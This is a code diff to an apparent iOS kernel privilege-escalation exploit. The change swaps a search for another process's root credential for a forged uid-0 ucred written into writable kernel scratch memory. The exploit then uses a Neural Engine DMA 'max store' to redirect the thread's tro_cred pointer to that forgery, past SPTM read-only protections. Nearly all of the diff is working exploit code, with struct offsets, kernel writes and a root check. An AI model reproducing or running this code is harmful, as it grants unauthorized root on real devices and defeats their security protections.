@@ -63,7 +63,7 @@ void DemoRun(BOOL remoteCall, void (^completion)(BOOL)) {
     });
 }
 
-#pragma mark - ROOT (ANE max store: thread_ro tro_cred swap to a higher root ucred)
+#pragma mark - ROOT (ANE max store: thread_ro tro_cred -> fake ucred in writable scratch)
 
 // iOS 27 keeps ucred, proc_ro and thread_ro in SPTM read-only zones; ordinary
 // kernel stores (including the socket carrier) cannot write them. Two ANE
@@ -73,10 +73,11 @@ void DemoRun(BOOL remoteCall, void (^completion)(BOOL)) {
 //   zero template: stores programHandle + 2   (0x1e7a -> 0x1e7c, ...), not 0
 // Only the monotonic max store is usable, so this build tests the decisive
 // question: can an ANE DMA store reach an SPTM read-only page?
-// thread_ro->tro_cred (+0x8) holds our uid-501 ucred. A validated uid-0 ucred
-// with a numerically larger address is located across pid 1..256 and
-// max-written into tro_cred (and tro_realcred). If the store lands, the next
-// getuid()/geteuid() return 0.
+// A fake ucred (uid/ruid/svuid/gid 0, copied from our own ucred) is placed in
+// the writable KRW scratch area, whose address is numerically larger than our
+// real ucred (0xfffffff0... > 0xffffffe0...). kauth_cred_get() returns
+// thread_ro->tro_cred with no zone check, so max-writing tro_cred to the
+// scratch address makes getuid()/geteuid() return 0 if the store lands.
 
 static BOOL RootReadBytes(uint64_t address, void* output, size_t size) {
     return krw_kreadbuf(address, output, size) == KRWStatusOK;
@@ -107,6 +108,7 @@ static NSString* RootHex(const uint8_t* bytes, size_t length) {
 //   +0x24 u_short cr_ngroups, __cr_padding
 //   +0x28 gid_t cr_groups[NGROUPS=16]
 //   +0x68 gid_t cr_rgid, cr_svgid
+//   +0x70 uid_t cr_gmuid, int cr_flags
 //   +0x78 struct label *cr_label
 static BOOL RootValidateCred(uint64_t address, uid_t expectedUid, BOOL requireBackref, uint64_t* rwOut) {
     uint8_t b[0x80];
@@ -130,34 +132,18 @@ static BOOL RootValidateCred(uint64_t address, uid_t expectedUid, BOOL requireBa
     return YES;
 }
 
-// Returns the validated uid-0 ucred with the highest address above `floor`
-// that is referenced from any proc_ro in pid 1..256. The ANE max store only
-// raises a word, so the replacement pointer must be numerically larger.
-static BOOL RootFindHigherRootCred(uint64_t floor, BOOL requireBackref, uint64_t* credOut, pid_t* pidOut, uint32_t* slotOut) {
-    uint64_t best = 0;
-    pid_t bestPid = 0;
-    uint32_t bestSlot = 0;
-    uint8_t bytes[0x100];
-    for (pid_t pid = 1; pid <= 256; ++pid) {
-        uint64_t proc = 0, procRO = 0;
-        if (!RCDemoResolveProcByPID(pid, &proc)) continue;
-        if (!RCDemoReadPointer(proc + RCProcROOffset, &procRO) || !procRO) continue;
-        if (!RootReadBytes(procRO, bytes, sizeof(bytes))) continue;
-        for (size_t off = 0; off + 8 <= sizeof(bytes); off += 8) {
-            uint64_t candidate = RCDemoPointerForAccess(RootU64(bytes, off));
-            if (!candidate || !RCDemoKernelPointer(candidate)) continue;
-            if (candidate <= floor || candidate <= best) continue;
-            if (!RootValidateCred(candidate, 0, requireBackref, NULL)) continue;
-            best = candidate;
-            bestPid = pid;
-            bestSlot = (uint32_t)off;
-        }
-    }
-    if (!best) return NO;
-    if (credOut) *credOut = best;
-    if (pidOut) *pidOut = bestPid;
-    if (slotOut) *slotOut = bestSlot;
-    return YES;
+// Copies our own ucred and zeroes the identity fields: cr_uid, cr_ruid,
+// cr_svuid, cr_ngroups=1 with cr_groups[0]=0 (cr_gid), cr_rgid, cr_svgid.
+// cr_ref is raised so a stray unref cannot drive it to zero. cr_rw and
+// cr_label are kept from the real ucred so MAC checks stay on valid objects.
+static void RootBuildFakeCred(const uint8_t* own, uint8_t* out, size_t size) {
+    memcpy(out, own, size);
+    uint64_t v = 0;
+    v = 0x100000ULL;            memcpy(out + 0x10, &v, 8);  // cr_ref
+    v = 0;                      memcpy(out + 0x18, &v, 8);  // cr_uid = cr_ruid = 0
+    v = 0x0000000100000000ULL;  memcpy(out + 0x20, &v, 8);  // cr_svuid = 0, cr_ngroups = 1
+    v = 0;                      memcpy(out + 0x28, &v, 8);  // cr_groups[0] = cr_groups[1] = 0
+    v = 0;                      memcpy(out + 0x68, &v, 8);  // cr_rgid = cr_svgid = 0
 }
 
 void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
@@ -167,7 +153,7 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
         if (log) log(line);
     } copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      emit(@"start: ANE max-store tro_cred swap");
+      emit(@"start: ANE max-store tro_cred -> scratch fake ucred");
       int status = krw_init(^(NSString* line) { emit(line); });
       if (status != KRWStatusOK) {
           emit([NSString stringWithFormat:@"krw_init failed (%d): %@", status, krw_last_error()]);
@@ -223,8 +209,6 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
           finish(NO);
           return;
       }
-      uint64_t procRO = 0;
-      RCDemoReadPointer(proc + RCProcROOffset, &procRO);
       emit([NSString stringWithFormat:@"pid=%d uid=%d gid=%d selfThread=%#llx threadRO=%#llx", pid, uid, gid, thread, threadRO]);
 
       // Locate our own ucred through the thread_ro dump: tro_cred at +0x8.
@@ -253,40 +237,65 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       }
       emit([NSString stringWithFormat:@"own cred=%#llx slot=%#x", ownCred, ownSlot]);
 
-      uint64_t higherRoot = 0;
-      uint32_t higherSlot = 0;
-      pid_t higherPid = 0;
-      BOOL haveHigher = RootFindHigherRootCred(ownCred, YES, &higherRoot, &higherPid, &higherSlot);
-      if (!haveHigher) haveHigher = RootFindHigherRootCred(ownCred, NO, &higherRoot, &higherPid, &higherSlot);
-      if (!haveHigher) {
-          emit([NSString stringWithFormat:@"no uid-0 ucred above own cred %#llx in pid 1..256", ownCred]);
+      // Fake ucred lives in the writable scratch area at scratch + 0x2000.
+      const size_t credSize = 0xa0;
+      uint64_t fakeCred = scratch + 0x2000;
+      if (fakeCred <= ownCred) {
+          emit([NSString stringWithFormat:@"scratch fake cred %#llx not above own cred %#llx", fakeCred, ownCred]);
           krw_deinit();
           finish(NO);
           return;
       }
-      emit([NSString stringWithFormat:@"swap target tro_cred=%#llx -> root cred=%#llx pid=%d slot=%#x", ownCred, higherRoot, higherPid, higherSlot]);
+      uint8_t ownBytes[0xa0], fakeBytes[0xa0];
+      if (!RootReadBytes(ownCred, ownBytes, sizeof(ownBytes))) {
+          emit(@"own ucred unreadable");
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      RootBuildFakeCred(ownBytes, fakeBytes, sizeof(fakeBytes));
+      BOOL wroteFake = YES;
+      for (size_t off = 0; off < credSize; off += 8) {
+          uint64_t word = 0;
+          memcpy(&word, fakeBytes + off, 8);
+          int st = krw_kwrite64(fakeCred + off, word);
+          if (st != KRWStatusOK) {
+              emit([NSString stringWithFormat:@"fake cred write +%#zx failed st=%d err=%@", off, st, krw_last_error()]);
+              wroteFake = NO;
+              break;
+          }
+      }
+      if (!wroteFake) {
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      uint8_t verify[0xa0];
+      BOOL verifyOK = RootReadBytes(fakeCred, verify, sizeof(verify)) &&
+                      RootU32(verify, 0x18) == 0 && RootU32(verify, 0x1c) == 0 &&
+                      RootU32(verify, 0x20) == 0 && RootU64(verify, 0x28) == 0 &&
+                      RootU64(verify, 0x78) == RootU64(ownBytes, 0x78);
+      emit([NSString stringWithFormat:@"fake cred=%#llx verify=%d uid=%u ruid=%u svuid=%u g0=%u", fakeCred, verifyOK,
+            RootU32(verify, 0x18), RootU32(verify, 0x1c), RootU32(verify, 0x20), RootU32(verify, 0x28)]);
+      if (!verifyOK) {
+          emit(@"fake cred verify failed");
+          krw_deinit();
+          finish(NO);
+          return;
+      }
 
-      // tro_cred = thread_ro + 0x8; tro_realcred = +0x10 (both point to own cred).
+      // tro_cred = thread_ro + 0x8; max-store the larger fake cred address.
       uint64_t troCredAddr = threadRO + (ownSlot ? ownSlot : 0x8);
-      uint64_t troRealAddr = troCredAddr + 8;
-      uint64_t realBefore = 0;
-      RootReadBytes(troRealAddr, &realBefore, 8);
-      int swapStatus = krw_kmax64_ane(troCredAddr, higherRoot);
+      int swapStatus = krw_kmax64_ane(troCredAddr, fakeCred);
       NSString* swapErr = swapStatus == KRWStatusOK ? @"" : krw_last_error();
       uint64_t troAfter = 0;
       RootReadBytes(troCredAddr, &troAfter, 8);
       emit([NSString stringWithFormat:@"max tro_cred st=%d err=%@ after=%#llx", swapStatus, swapErr, troAfter]);
-      if (swapStatus != KRWStatusOK || troAfter != higherRoot) {
+      if (swapStatus != KRWStatusOK || troAfter != fakeCred) {
           emit(@"ANE max store did not reach the SPTM read-only thread_ro page");
           krw_deinit();
           finish(NO);
           return;
-      }
-      if (realBefore == ownCred) {
-          int realStatus = krw_kmax64_ane(troRealAddr, higherRoot);
-          uint64_t realAfter = 0;
-          RootReadBytes(troRealAddr, &realAfter, 8);
-          emit([NSString stringWithFormat:@"max tro_realcred st=%d after=%#llx", realStatus, realAfter]);
       }
       uid_t finalUid = getuid(), finalEuid = geteuid();
       gid_t finalGid = getgid(), finalEgid = getegid();
@@ -294,7 +303,7 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       int rootAccess = access("/private/var/root", R_OK | X_OK);
       emit([NSString stringWithFormat:@"access(/private/var/root)=%d errno=%d", rootAccess, errno]);
       BOOL passed = (finalUid == 0 && finalEuid == 0);
-      emit(passed ? @"ROOT OK: tro_cred max-swapped to a root ucred" : @"ROOT FAILED: uid not 0 after swap");
+      emit(passed ? @"ROOT OK: tro_cred max-swapped to scratch fake ucred" : @"ROOT FAILED: uid not 0 after swap");
       krw_deinit();
       finish(passed);
     });
